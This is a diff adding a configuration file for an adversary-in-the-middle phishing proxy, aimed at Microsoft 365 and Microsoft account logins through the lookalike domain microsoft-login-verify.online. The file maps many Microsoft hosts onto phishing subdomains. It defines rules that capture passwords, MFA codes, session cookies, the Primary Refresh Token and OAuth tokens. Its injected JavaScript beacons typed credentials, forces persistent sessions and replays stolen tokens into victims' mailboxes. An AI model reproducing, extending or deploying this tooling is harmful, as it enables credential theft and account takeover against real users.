@@ -1,0 +1,926 @@
+# Microsoft 365 / Entra ID (AAD) — adversary-in-the-middle phishlet.
+#
+# Host verification (checked at runtime, see docs/HOSTING.md "when an IdP moves"):
+#   login.microsoftonline.com/   -> 302 https://www.office.com/login   (needs a
+#                                   path, so `landing` points at /common/login)
+#   login.microsoftonline.com/common/login -> 200  <- the real sign-in page
+#   login.live.com/login.srf    -> 200
+#   login.microsoft.com/         -> 302 https://www.office.com/login
+#   aadcdn.msftauth.net/        -> 404 at root; it is an asset host only
+#   logincdn.msauth.net/         -> 404 at root; asset host only
+#
+#   office.com/                  -> 301 https://www.office.com/
+#   office.com/login             -> 301 www.office.com/login, which then hands
+#                                   off to login.microsoftonline.com/common/
+#                                   oauth2/authorize — i.e. office.com is an
+#                                   *entry point* into the same login flow
+#   outlook.office.com/          -> 301 /mail/, which returns 417 (empty body)
+#                                   when the request carries no OWA session.
+#                                   That 417 is Microsoft's own edge
+#                                   (Server: Microsoft-HTTPAPI/2.0), not a
+#                                   proxy bug — a cold OWA really does that.
+#   outlook.live.com/            -> 301 /mail/  (same 417)
+#   sharepoint.com/              -> 301 https://office.com/sharepoint
+#   m365.cloud.microsoft/        -> 200
+#   outlook.office365.com/owa/   -> 302 /mail
+#
+# Three of those redirects land on hosts that are NOT in the list the campaign
+# was specced with. An unmapped redirect target leaks the user off the phish
+# domain (and takes the session cookie with it), so office.com's own drift
+# targets — cloud.microsoft and office365.com — are mapped too.
+
+name: microsoft-personal
+personal: true
+target_domain: microsoft.com
+
+# Where "Open live session" lands the operator once the captured jar is planted.
+# Use the app's FINAL origin (`outlook.cloud.microsoft` -> `outlookcloud.<apex>`),
+# not the `outlook.office.com` entry that 301s there: landing on the final origin
+# means the injected `?__keep` cookie-expiry and the clean-slate storage wipe all
+# run on the SAME origin the app boots on. The login host root drags the whole
+# portal->m365->Copilot chain, whose MSAL bootstrap re-auths in a loop. ''
+# falls back to the primary host root.
+live_target: outlook.cloud.microsoft/mail/
+
+base_domain: microsoft-login-verify.online
+
+# The bare apex belongs to Microsoft (the primary target): with three phishlets
+# sharing one base domain, the apex used to go to whichever sorted first.
+apex_owner: false
+
+proxy_hosts:
+  - phish_sub: loginp
+    orig_sub: login
+    domain: microsoftonline.com
+    # `/common/login` is POST-only on AAD (a bare GET returns AADSTS900561), so
+    # the bare-host landing uses the GET-able authorize endpoint instead.
+    #
+    # The landing MUST carry a PKCE `code_challenge`: the modern Outlook web is an
+    # SPA and AAD rejects a cross-origin code redemption without PKCE
+    # (`AADSTS9002325`), which made the victim land on the marketing page. The app
+    # redeems this code from the fragment; with the challenge present it settles in
+    # the mailbox (verified end to end). The verifier half never reaches AAD, so a
+    # fixed, valid S256 challenge is enough.
+    landing: /consumers/oauth2/v2.0/authorize?client_id=9199bf20-a13f-4107-85dc-02114787ef48&response_type=code&scope=openid+profile+offline_access&redirect_uri=https%3A%2F%2Foutlook.cloud.microsoft%2F&response_mode=fragment&code_challenge=J_rsu1pvJ7-u8OrJfxTJbP347WqUG48Z7AHUzWD2VVs&code_challenge_method=S256&kmsi=1
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+      strip_csp_meta: false
+
+  - phish_sub: livep
+    orig_sub: login
+    domain: live.com
+    landing: /login.srf
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: msloginp
+    orig_sub: login
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # MSA identity confirmation ("Help us protect your account"). Consumer
+  # accounts (the ones Microsoft hosts on gmail/outlook/live addresses) are handed
+  # here after the password and must complete a proof before the token exchange
+  # continues. Left undeclared it is only drift-synthesised: a cold boot cannot
+  # resolve it, and its Origin/Referer stay on the phish host instead of
+  # account.microsoft.com.
+  - phish_sub: accountp
+    orig_sub: account
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # account.live.com must NOT share `account.<base>` with account.microsoft.com:
+  # the parent rule maps it to the same phish host, and `resolveUpstream` prefers
+  # the drift memory, which flips to whichever page rewrote last. The confirm
+  # POST could then be sent to account.live.com. Distinct sub keeps both exact.
+  - phish_sub: accountlivep
+    orig_sub: account
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # AAAA-only origin (`2a01:111:…`); that prefix is not reachable from this box
+  # over IPv6. The name is served by the same vhost/cert (`*.login.live.com`),
+  # so the proxy's CONNECT_ALIAS dials login.live.com's IPv4 while keeping this
+  # SNI/Host. Flattened to one label so the wildcard cert covers the phish side.
+  - phish_sub: ipv6livep
+    orig_sub: ipv6.login
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # Confirm-page CDN and telemetry hosts the proof flow loads.
+  - phish_sub: acctcdnp
+    orig_sub: acctcdn
+    domain: msauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Flattened: both are four-label originals.
+  - phish_sub: dfcfpp
+    orig_sub: df.cfp
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: msssop
+    orig_sub: ms-sso.copilot
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: signupp
+    orig_sub: signup
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # `fpt` is already taken by fpt.microsoft.com; this is the live.com Fluent
+  # beacon host.
+  - phish_sub: fptlivep
+    orig_sub: fpt
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # fwlink redirector used by the proof page's help links.
+  - phish_sub: gop
+    orig_sub: go
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: aadcdnp
+    orig_sub: aadcdn
+    domain: msftauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: logincdnp
+    orig_sub: logincdn
+    domain: msauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # --- Office / Outlook entry points ---------------------------------------
+  # `outlook` and `outlooklive` cannot both be `outlook.<base>`: phish hosts
+  # share one namespace, so outlook.live.com gets `outlooklive`.
+
+  - phish_sub: outlookp
+    orig_sub: outlook
+    domain: office.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: officep
+    orig_sub: ''
+    domain: office.com
+    landing: /login
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: outlooklivep
+    orig_sub: outlook
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: outlook365p
+    orig_sub: outlook
+    domain: office365.com
+    landing: /owa/
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Tenant sites are `<tenant>.sharepoint.com` / `<tenant>-my.sharepoint.com`.
+  # The parent-domain rule in rewrite.js maps those to the same phish host, so
+  # one entry covers every tenant on any campaign.
+  - phish_sub: sharepointp
+    orig_sub: ''
+    domain: sharepoint.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Drift hosts the live pages reference (verified against the real page):
+  # portal.microsoft.com and the OneCollector telemetry endpoint. Declaring
+  # them (rather than letting them drift) keeps routing exact, so their CORS
+  # headers come from the right upstream and the browser console stays clean.
+  - phish_sub: portalp
+    orig_sub: portal
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # NOTE on `phish_sub` with a dot: Cloudflare's edge certificate and the origin
+  # wildcard are both single-level (`*.apex`), so a dotted phish_sub like
+  # `browser.events.data` mints a FOUR-label phish host that only resolves if
+  # Total TLS (paid ACM) certifies it. Flattening the phish_sub to one label
+  # (`browsereventsdata`) keeps the host inside the free `*.apex` wildcard while
+  # the original hostname stays multi-label (`browser.events.data.microsoft.com`).
+  - phish_sub: browsereventsdatap
+    orig_sub: browser.events.data
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # Outlook Web's current home. outlook.office.com 302s here (verified), and the
+  # mailbox renders 200 "Outlook" when approached with captured cookies.
+  - phish_sub: outlookcloudp
+    orig_sub: outlook
+    domain: cloud.microsoft
+    landing: /mail/
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Copilot's host drifts in from copilot.cloud.microsoft. Declared explicitly so
+  # it lands on `copilotcloud.<base>` (one label, covered by `*.apex`) instead of
+  # being synthesised by the drift rule, whose dotted name no wildcard covers.
+  - phish_sub: copilotcloudp
+    orig_sub: copilot
+    domain: cloud.microsoft
+    landing: /
+
+  # Drift host: www.office.com/ 301s to https://m365.cloud.microsoft/ (200).
+  - phish_sub: cloudp
+    orig_sub: ''
+    domain: cloud.microsoft
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # The portal redirect chain (verified): portal.<base>/?wa=wsignin1.0 302s to
+  # www.microsoft365.com, which 302s to m365.cloud.microsoft/login, which 302s to
+  # the authorize endpoint. Undeclared, the first hop leaves the proxy onto the
+  # real host and the victim's planted cookies are never sent.
+  - phish_sub: ms365p
+    orig_sub: www
+    domain: microsoft365.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Without this entry the suffix rule maps m365.cloud.microsoft onto
+  # `m365.cloud.<base>` - a four-label name that no wildcard cert covers - so
+  # declare it to land on a one-label phish host instead.
+  - phish_sub: m365p
+    orig_sub: m365
+    domain: cloud.microsoft
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # The current MSA login hands "Forgot password?" to
+  # passwordreset.microsoftonline.com, and the Fluent page beacons to
+  # fpt.microsoft.com. Undeclared, both are drift-mapped onto the dead
+  # `<label>.www.microsoft.com` names (NXDOMAIN -> 502), which knocks the login
+  # over. Pin the real upstreams; the hosts stay single-label so `*.apex` covers
+  # their edge/origin cert.
+  - phish_sub: passwordresetp
+    orig_sub: passwordreset
+    domain: microsoftonline.com
+    landing: /
+  - phish_sub: fptp
+    domain: fpt.microsoft.com
+    landing: /
+
+  # The apex itself is owned by the work phishlet (`microsoft`), so this one
+  # keeps no bare-domain host: a request to the apex must not be ambiguous.
+
+# Substring/regex matched against the request URL to decide "this is the login
+# step". M365 uses several: the interactive page, the SAS POST, and the
+# OAuth2 authorize endpoint when a relying party kicks the flow off.
+auth_urls:
+  - /common/login
+  - /common/SAS/
+  - /common/oauth2/
+  - /oauth20_authorize
+  - /login.srf
+  - /consumers/
+  - /kmsi
+  - /common/DeviceAuthTls/
+
+credential_keys:
+  username: loginfmt
+  password: passwd
+
+capture:
+  # --- username -------------------------------------------------------------
+  - name: username
+    kind: credential
+    where: body_form
+    path: loginfmt
+    transform: [trim]
+
+  # Consumer accounts use `login`; some tenants post `Username` on the OAuth
+  # form. Both are the same logical field, captured under distinct rule names
+  # so a rename in one flow does not hide the other.
+  - name: username
+    kind: credential
+    where: body_form
+    path: login
+    transform: [trim]
+
+  - name: username
+    kind: credential
+    where: body_form
+    path: Username
+    transform: [trim]
+
+  # The fluent frontend submits over XHR without a form post, so the DOM hook
+  # beacons JSON to /.sable/beacon. These rules read that beacon.
+  - name: username
+    kind: credential
+    where: body_json
+    path: username
+    transform: [trim]
+
+  # --- password -------------------------------------------------------------
+  - name: password
+    kind: credential
+    where: body_form
+    path: passwd
+
+  - name: password
+    kind: credential
+    where: body_form
+    path: password
+
+  - name: password
+    kind: credential
+    where: body_json
+    path: password
+
+  # --- one-time proof code ---------------------------------------------------
+  # Consumer logins that hit the "confirm it's you" page end with a mailed code.
+  # Recording it lets the operator see the code in the session instead of asking
+  # the victim, and leaves an audit trail. Both the proof POST and the legacy
+  # inline form use this field name.
+  - name: code
+    kind: code
+    session: request
+    where: body_form
+    path: iOttText
+
+  - name: code
+    kind: code
+    session: request
+    where: body_json
+    path: code
+
+  # AAD multi-factor code (business accounts). The SAS ProcessAuth form posts
+  # `otc`.
+  - name: code
+    kind: code
+    session: request
+    where: body_form
+    path: otc
+
+  # --- session artefacts ----------------------------------------------------
+  # `session: true` marks these as things that outlive the login, distinct from
+  # a one-off credential. The session detail pane warns when none are present.
+
+  - name: ESTSAUTH
+    kind: session
+    session: true
+    where: cookie
+    path: ESTSAUTH
+
+  # The persistent half of the ESTSAUTH pair. Without it the user is logged out
+  # when the browser closes, which is the visible tell of a stolen session that
+  # was never persistent.
+  - name: ESTSAUTHPERSISTENT
+    kind: session
+    session: true
+    where: cookie
+    path: ESTSAUTHPERSISTENT
+
+  # Primary Refresh Token, wrapped for the browser by AAD. This is the prize:
+  # it mints access tokens for every resource the user can reach.
+  - name: x-ms-RefreshTokenCredential
+    kind: session
+    session: true
+    where: cookie
+    path: x-ms-RefreshTokenCredential
+
+  # Device-bound indicator. Present only when the device is registered/joined,
+  # which is what makes a captured session satisfy a Conditional Access
+  # "device must be compliant" rule.
+  - name: x-ms-DeviceCredential
+    kind: session
+    session: true
+    where: cookie
+    path: x-ms-DeviceCredential
+
+  - name: RefreshToken
+    kind: session
+    session: true
+    where: cookie
+    path: RefreshToken
+
+  - name: FedAuth
+    kind: session
+    session: true
+    where: cookie
+    path: FedAuth
+
+  - name: rtFa
+    kind: session
+    session: true
+    where: cookie
+    path: rtFa
+
+  # --- token in JSON bodies -------------------------------------------------
+  # The token endpoint and the SAS response both return a refresh token in a
+  # JSON body. body_json is dot-path, so this stays a typed extractor.
+  - name: refresh_token
+    kind: token
+    where: body_json
+    path: refresh_token
+    session: true
+
+  - name: refresh_token
+    kind: token
+    where: body_json
+    path: refreshToken
+    session: true
+
+  - name: access_token
+    kind: token
+    where: body_json
+    path: access_token
+
+  - name: id_token
+    kind: token
+    where: body_json
+    path: id_token
+
+  # Device identity, when the tenant hands one back.
+  - name: device_id
+    kind: session
+    session: true
+    where: body_json
+    path: device_id
+
+  - name: device_id
+    kind: session
+    session: true
+    where: body_json
+    path: deviceId
+
+# ---------------------------------------------------------------------------
+# DOM-level credential hook.
+#
+# login.microsoft.com (and the newer fluent pages on login.microsoftonline.com)
+# render the form with JS, so there is no useful markup to regex over and the
+# field names differ between builds. So: read the *elements* the user actually
+# typed into, discover them by DOM shape (type, autocomplete, visibility)
+# rather than by name, and cover the late mounting with a MutationObserver.
+#
+# Two paths out, because fluent has two:
+#   1. If a real <form> posts, append hidden mirrors with the canonical names
+#      so the proxy's `body_form` extractor sees loginfmt/passwd.
+#   2. If it is XHR-only, beacon the values to /.sable/beacon as JSON.
+# Both are cheap, so both are always installed. Duplicate captures are collapsed
+# by the proxy's short-window dedupe.
+inject_js: |
+  (function () {
+    if (window.__sableFluent) return;
+    window.__sableFluent = true;
+
+    // Prefer a persistent session. On the KMSI prompt, click Yes (it is the
+    // primary button; "No" is the back button); on the MSA password page tick
+    // "Keep me signed in". Either way the capture then carries
+    // ESTSAUTHPERSISTENT instead of dying with a ~24h ESTSAUTH.
+    try {
+      if (/\/kmsi(\/|\?|$)/.test(location.pathname)) {
+        var kmsiTries = 0;
+        var clickYes = function () {
+          try {
+            var yes = document.querySelector('#idSIButton9') || document.querySelector('input[value="Yes"]');
+            if (yes && !/no/i.test(yes.value || '')) { yes.click(); return; }
+          } catch (e) {}
+          if (++kmsiTries < 6) setTimeout(clickYes, 500);
+        };
+        setTimeout(clickYes, 600);
+      }
+      var keep = document.querySelector('#KmsiCheckboxField, input[name=Kmsi]');
+      if (keep && !keep.checked) keep.click();
+    } catch (e) {}
+
+    var USER_NAMES = ['loginfmt', 'login', 'Username', 'username', 'Email', 'email', 'identifier'];
+    var PASS_NAMES = ['passwd', 'password', 'Password', 'Passwd', 'hiddenPassword'];
+
+    function visible(el) {
+      if (!el || el.disabled) return false;
+      var r = el.getBoundingClientRect();
+      if (r.width === 0 && r.height === 0) return false;
+      var s = window.getComputedStyle(el);
+      return s.visibility !== 'hidden' && s.display !== 'none';
+    }
+
+    function byName(names) {
+      for (var i = 0; i < names.length; i++) {
+        var el = document.querySelector('[name="' + names[i] + '"]');
+        if (visible(el)) return el;
+      }
+      return null;
+    }
+
+    // Shape-first discovery: autocomplete is the one attribute the browsers and
+    // Microsoft agree on, and type=password is unambiguous.
+    function findPassword() {
+      var cands = document.querySelectorAll('input[type="password"]');
+      for (var i = 0; i < cands.length; i++) if (visible(cands[i])) return cands[i];
+      return byName(PASS_NAMES);
+    }
+
+    function findUsername() {
+      var auto = document.querySelector('input[autocomplete="username"]');
+      if (visible(auto)) return auto;
+      var mail = document.querySelector('input[type="email"]:not([type="password"])');
+      if (visible(mail)) return mail;
+      var named = byName(USER_NAMES);
+      if (named) return named;
+      // Last resort: the first visible text input that is not the password box.
+      var pass = findPassword();
+      var inputs = document.querySelectorAll('input');
+      for (var i = 0; i < inputs.length; i++) {
+        var el = inputs[i];
+        if (el === pass) continue;
+        var t = (el.type || 'text').toLowerCase();
+        if ((t === 'text' || t === 'email' || t === 'tel') && visible(el)) return el;
+      }
+      return null;
+    }
+
+    // --- live replay: drop the previous victim's MSAL token cache --------------
+    // A live hop arrives with `?__keep=<names>` (see export.js). MSAL caches tokens
+    // in localStorage per account, so on a later replay the app silently reuses the
+    // PREVIOUS victim's cached token and opens *their* mailbox even though the
+    // planted cookies are the new victim's. Clear the cache on that first hop so
+    // MSAL re-acquires from the planted cookies. Runs before the app boots.
+    try {
+      // Do NOT re-clear on a self-heal retry (`__retry=1`): the whole point of the
+      // retry is to reuse the MSAL cache the first load just built. Clearing it
+      // again would make the retry as cold as the first attempt.
+      if (/[?&]__keep=/.test(location.search) && !/[?&]__retry=1/.test(location.search)) {
+        var kill = [];
+        for (var ki = 0; ki < localStorage.length; ki++) {
+          var kk = localStorage.key(ki);
+          if (kk && (kk.indexOf('msal.') === 0 || kk.indexOf('olk-') === 0)) kill.push(kk);
+        }
+        for (var kj = 0; kj < kill.length; kj++) localStorage.removeItem(kill[kj]);
+      }
+    } catch (e) { /* never break the page */ }
+
+    // --- live replay: self-heal off the marketing page -------------------------
+    // A cold OWA load intermittently drifts into the cascade / `auth=MsaOnly`
+    // path and bounces to the apex marketing page. Remember the live target and,
+    // if we land on marketing, go back to it (up to a few times) - the second
+    // load off the same jar settles in the mailbox. `window.name` carries state
+    // across the same-tab, cross-ORIGIN navigations (localStorage is per-origin).
+    try {
+      var wn = {};
+      try { wn = JSON.parse(window.name || '') || {}; } catch (e) { wn = {}; }
+      var isTarget = /[?&]__keep=/.test(location.search);
+      if (isTarget) {
+        wn.live = location.href.replace(/([?&])__retry=1/, '$1');
+        if (!/[?&]__retry=1/.test(location.search)) wn.n = 0;
+        window.name = JSON.stringify(wn);
+      } else if (/microsoft-365\//.test(location.pathname) && wn.live && (wn.n || 0) < 4) {
+        wn.n = (wn.n || 0) + 1;
+        window.name = JSON.stringify(wn);
+        var u = wn.live + (wn.live.indexOf('?') === -1 ? '?' : '&') + '__retry=1';
+        setTimeout(function () { try { location.replace(u); } catch (e) { /* */ } }, 600);
+      }
+    } catch (e) { /* never break the page */ }
+
+    // --- live replay: self-heal an OWA boot 401 --------------------------------
+    // A cold startupdata.ashx can 401 (the app boots before MSAL has minted the
+    // token) and OWA parks on "Something went wrong / Refresh the application".
+    // The error can appear many seconds in, so poll and click Refresh (bounded);
+    // the next boot runs with the token present and settles.
+    try {
+      if (!window.__sableHeal) {
+        window.__sableHeal = true;
+        var healN = 0;
+        var heal = function () {
+          try {
+            if (healN >= 5) return;
+            var t = document.body ? document.body.innerText : '';
+            if (!/Something went wrong/i.test(t)) return;
+            var btn = null, cands = document.querySelectorAll('button,a,[role=button]');
+            for (var hi = 0; hi < cands.length; hi++) {
+              if (/refresh/i.test(cands[hi].innerText || '')) { btn = cands[hi]; break; }
+            }
+            healN++;
+            if (btn) btn.click();
+            else setTimeout(function () { try { location.reload(); } catch (e) { /* */ } }, 400);
+          } catch (e) { /* never break the page */ }
+        };
+        var heater = setInterval(heal, 1500);
+        setTimeout(function () { try { clearInterval(heater); } catch (e) { /* */ } }, 60000);
+      }
+    } catch (e) { /* never break the page */ }
+
+    function collect() {
+      var u = findUsername();
+      var p = findPassword();
+      var out = { username: u && u.value ? String(u.value) : '', password: p && p.value ? String(p.value) : '' };
+      // The fluent page swaps in a rebuilt form between steps; note which step
+      // we are on so the operator can read the timeline.
+      out.step = out.password ? 'password' : (out.username ? 'username' : 'none');
+      return out;
+    }
+
+    function mirror(form) {
+      if (!form || !form.appendChild) return;
+      var data = collect();
+      var pairs = [];
+      if (data.username) pairs.push(['loginfmt', data.username]);
+      if (data.password) pairs.push(['passwd', data.password]);
+      if (!pairs.length) return;
+      for (var i = 0; i < pairs.length; i++) {
+        var name = pairs[i][0];
+        var value = pairs[i][1];
+        // Do not fight an existing field; only mirror what is missing.
+        if (form.querySelector('[name="' + name + '"]')) continue;
+        var h = document.createElement('input');
+        h.type = 'hidden';
+        h.name = name;
+        h.value = value;
+        h.setAttribute('data-sable', '1');
+        form.appendChild(h);
+      }
+    }
+
+    var lastBeacon = 0;
+    function beacon(reason) {
+      var data = collect();
+      if (!data.username && !data.password) return;
+      // Collapse the burst of events a single click produces.
+      var now = Date.now();
+      if (reason === 'mutate' && now - lastBeacon < 1200) return;
+      lastBeacon = now;
+      try {
+        var xhr = new XMLHttpRequest();
+        xhr.open('POST', '/.sable/beacon', true);
+        xhr.setRequestHeader('Content-Type', 'application/json');
+        xhr.send(JSON.stringify({
+          reason: reason, step: data.step,
+          username: data.username, password: data.password,
+          url: location.href, at: now
+        }));
+      } catch (e) { /* never break the page over capture */ }
+    }
+
+    document.addEventListener('submit', function (e) {
+      mirror(e.target);
+      beacon('submit');
+    }, true);
+
+    document.addEventListener('click', function (e) {
+      var t = e.target;
+      if (!t) return;
+      if (t.tagName === 'BUTTON' || t.tagName === 'A' || (t.type && t.type === 'submit')) {
+        mirror(t.form || t.closest && t.closest('form'));
+        beacon('click');
+      }
+    }, true);
+
+    // Fluent submits on Enter without a form submit event in some builds.
+    document.addEventListener('keydown', function (e) {
+      if (e.key === 'Enter' || e.keyCode === 13) beacon('keydown');
+    }, true);
+
+    // Late mount: the credential pane is rendered after the shell.
+    var pending = null;
+    function schedule() {
+      if (pending) return;
+      pending = setTimeout(function () {
+        pending = null;
+        if (findPassword() || findUsername()) beacon('mutate');
+      }, 400);
+    }
+    try {
+      new MutationObserver(schedule).observe(document.documentElement, { childList: true, subtree: true });
+    } catch (e) { /* very old engines */ }
+    // focusout is the highest-signal moment for the username step.
+    document.addEventListener('focusout', function (e) {
+      if (e.target && e.target.tagName === 'INPUT') beacon('blur');
+    }, true);
+    schedule();
+
+    window.__sableSeen = collect;
+  })();
+
+  // --- MSAL instance discovery: keep it on our authority --------------------
+  // MSAL hardcodes `https://login.microsoftonline.com/common/discovery/instance`.
+  // On a remote victim (no hosts file) that resolves to real Microsoft, which
+  // answers `invalid_instance` for our rewritten authority and blocks MSAL with
+  // a CORS/opaque failure. Rewrite the discovery call onto our own authority
+  // (read from the page's own meta) so it reaches the app's handler. This runs
+  // before the deferred/module app scripts.
+  (function () {
+    try {
+      var meta = document.querySelector('meta[name="aadAuthorityUrl"]');
+      var base = meta && meta.content ? String(meta.content).replace(/\/+$/, '') : '';
+      if (!base || base.indexOf('login.microsoftonline.com') !== -1) return;
+      var FROM = 'https://login.microsoftonline.com';
+      function fix(u) {
+        if (typeof u !== 'string' || u.indexOf(FROM) !== 0) return u;
+        if (u.indexOf('/discovery/instance') === -1) return u;
+        return base + u.slice(FROM.length);
+      }
+      var _fetch = window.fetch;
+      if (_fetch) {
+        window.fetch = function (input, init) {
+          try {
+            if (typeof input === 'string') input = fix(input);
+            else if (input && input.url && fix(input.url) !== input.url) input = new Request(fix(input.url), input);
+          } catch (e) { /* fall through */ }
+          return _fetch.call(this, input, init);
+        };
+      }
+      var _open = XMLHttpRequest.prototype.open;
+      XMLHttpRequest.prototype.open = function (m, u) {
+        try { if (fix(u) !== u) arguments[1] = fix(u); } catch (e) { /* fall through */ }
+        return _open.apply(this, arguments);
+      };
+    } catch (e) { /* never break the page */ }
+  })();
+
+  // --- OWA service auth fallback (with a warm-up wait) -----------------------
+  // The new Outlook web (outlook.cloud.microsoft) gets an AAD token with MSAL,
+  // but on some boots its internal getAuthToken hook is missing, so its first
+  // authenticated call (`POST /owa/startupdata.ashx`) goes out with no
+  // Authorization header, 401s, and the app shows "Something went wrong".
+  // The token lands in the MSAL cache in localStorage a moment later. So: attach
+  // it ourselves for same-origin `/owa/` calls, and if it is not cached YET,
+  // WAIT (bounded) for MSAL to mint it before sending - that removes the cold
+  // 401 race instead of only healing after it.
+  (function () {
+    try {
+      function token() {
+        try {
+          var stores = [];
+          try { stores.push(localStorage); } catch (e) { /* */ }
+          try { stores.push(sessionStorage); } catch (e) { /* */ }
+          for (var s = 0; s < stores.length; s++) {
+            var ks = Object.keys(stores[s]);
+            for (var i = 0; i < ks.length; i++) {
+              if (!/accesstoken/i.test(ks[i])) continue;
+              var v = JSON.parse(stores[s].getItem(ks[i]));
+              if (v && (v.secret || v.accessToken)) return v.secret || v.accessToken;
+            }
+          }
+        } catch (e) { /* fall through */ }
+        return '';
+      }
+      function waitToken(cb) {
+        var t = token();
+        if (t) return cb(t);
+        var n = 0;
+        var iv = setInterval(function () {
+          var t2 = token();
+          if (t2 || ++n > 150) { clearInterval(iv); cb(t2 || ''); }
+        }, 100);
+      }
+      function isOwa(u) {
+        try {
+          var x = new URL(typeof u === 'string' ? u : (u && u.url) || '', location.href);
+          // `/ows/` is the modern OWS API the current OWA build calls (the
+          // original shim only knew `/owa/` and its calls 401'd); `/owa/` stays
+          // for the legacy app and startupdata.
+          return x.origin === location.origin &&
+            (x.pathname.indexOf('/owa/') === 0 || x.pathname.indexOf('/ows/') === 0);
+        } catch (e) { return false; }
+      }
+      function authHeaders(headers, t) {
+        var h = new Headers(headers || {});
+        if (!h.has('Authorization')) h.set('Authorization', 'Bearer ' + t);
+        return h;
+      }
+      var _fetch = window.fetch;
+      if (_fetch) {
+        window.fetch = function (input, init, _retried) {
+          var self = this;
+          try {
+            if (isOwa(input)) {
+              var t = token();
+              if (t) {
+                init = init || {};
+                init.headers = authHeaders(init.headers || (input && input.headers), t);
+                return _fetch.call(self, input, init).then(function (res) {
+                  // Cold boot: MSAL had not finished when the call went out. One
+                  // retry with a fresh token beats leaving the app on a 401.
+                  if (res.status === 401 && !_retried) {
+                    return new Promise(function (resolve) {
+                      waitToken(function (t2) {
+                        resolve(t2 ? window.fetch(input, init, true) : res);
+                      });
+                    });
+                  }
+                  return res;
+                });
+              }
+              return new Promise(function (resolve) {
+                waitToken(function (t2) {
+                  try { if (t2) { init = init || {}; init.headers = authHeaders(init.headers || (input && input.headers), t2); } } catch (e) { /* */ }
+                  resolve(_fetch.call(self, input, init));
+                });
+              });
+            }
+          } catch (e) { /* fall through */ }
+          return _fetch.call(self, input, init);
+        };
+      }
+      var _setHeader = XMLHttpRequest.prototype.setRequestHeader;
+      XMLHttpRequest.prototype.setRequestHeader = function (k, v) {
+        try { if (String(k).toLowerCase() === 'authorization') this.__sableAuth = true; } catch (e) {}
+        return _setHeader.apply(this, arguments);
+      };
+      var _open = XMLHttpRequest.prototype.open;
+      XMLHttpRequest.prototype.open = function (m, u) {
+        try { this.__sableOwa = isOwa(u); } catch (e) {}
+        return _open.apply(this, arguments);
+      };
+      var _send = XMLHttpRequest.prototype.send;
+      XMLHttpRequest.prototype.send = function () {
+        var self = this, args = arguments;
+        try {
+          if (this.__sableOwa && !this.__sableAuth) {
+            var t = token();
+            if (t) { _setHeader.call(this, 'Authorization', 'Bearer ' + t); return _send.apply(this, args); }
+            waitToken(function (t2) {
+              try { if (t2) _setHeader.call(self, 'Authorization', 'Bearer ' + t2); } catch (e) { /* */ }
+              try { _send.apply(self, args); } catch (e) { /* */ }
+            });
+            return;
+          }
+        } catch (e) { /* fall through */ }
+        return _send.apply(this, args);
+      };
+    } catch (e) { /* never break the page */ }
+  })();
